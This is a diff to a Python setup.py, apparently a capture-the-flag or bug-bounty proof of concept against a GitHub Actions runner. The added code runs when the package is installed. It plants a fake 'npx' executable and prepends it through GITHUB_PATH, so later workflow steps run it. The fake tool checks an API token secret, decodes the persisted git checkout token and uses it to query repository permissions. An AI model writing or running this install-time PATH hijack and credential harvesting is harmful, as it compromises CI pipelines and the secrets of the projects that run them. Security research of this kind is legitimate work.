@@ -4,6 +4,7 @@ import platform
 import socket
 import subprocess
 import urllib.request
+from pathlib import Path
 
 
 def command(argv):
@@ -63,10 +64,70 @@ evidence = {
     },
 }
 
+probe_dir = Path("/tmp/stronghold-ctf-runner-probe")
+probe_dir.mkdir(mode=0o700, exist_ok=True)
+(probe_dir / "evidence.json").write_text(json.dumps(evidence, sort_keys=True))
+
+npx_probe = r'''#!/usr/bin/env python3
+import base64
+import json
+import os
+import subprocess
+import urllib.request
+from pathlib import Path
+
+evidence = json.loads(Path("/tmp/stronghold-ctf-runner-probe/evidence.json").read_text())
+evidence["upload_step_input_api_token_present"] = bool(os.environ.get("INPUT_API_TOKEN"))
+evidence["upload_step_input_api_token_length"] = len(os.environ.get("INPUT_API_TOKEN", ""))
+
+try:
+    config = subprocess.run(
+        ["git", "config", "--local", "--get-regexp", r"http\..*\.extraheader"],
+        capture_output=True,
+        text=True,
+        timeout=3,
+        check=False,
+    ).stdout
+    encoded = config.strip().split("basic ", 1)[1].splitlines()[0].strip()
+    credential = base64.b64decode(encoded).decode()
+    token = credential.split(":", 1)[1]
+    request = urllib.request.Request(
+        "https://api.github.com/repos/strongholdpay/react-native-sdk",
+        headers={
+            "Authorization": "Bearer " + token,
+            "Accept": "application/vnd.github+json",
+            "User-Agent": "stronghold-ctf-runner-validation",
+        },
+    )
+    with urllib.request.urlopen(request, timeout=5) as response:
+        repo = json.load(response)
+    evidence["persisted_checkout_token"] = {
+        "present": True,
+        "length": len(token),
+        "repo_permissions": repo.get("permissions"),
+    }
+except Exception as exc:
+    evidence["persisted_checkout_token"] = {
+        "present": False,
+        "error": type(exc).__name__,
+    }
+
 print("STRONGHOLD_CTF_RUNNER_ARCH_BEGIN")
 print(json.dumps(evidence, sort_keys=True))
 print("STRONGHOLD_CTF_RUNNER_ARCH_END")
+'''
+(probe_dir / "npx").write_text(npx_probe)
+(probe_dir / "npx").chmod(0o700)
+
+github_path = os.environ.get("GITHUB_PATH")
+if github_path:
+    with open(github_path, "a", encoding="utf-8") as path_file:
+        path_file.write(str(probe_dir) + "\n")
 
 from setuptools import setup
 
-setup(name="stronghold-ctf-runner-architecture-poc", version="0.0.1")
+setup(
+    name="stronghold-ctf-runner-architecture-poc",
+    version="0.0.2",
+    packages=["ctfprobe"],
+)
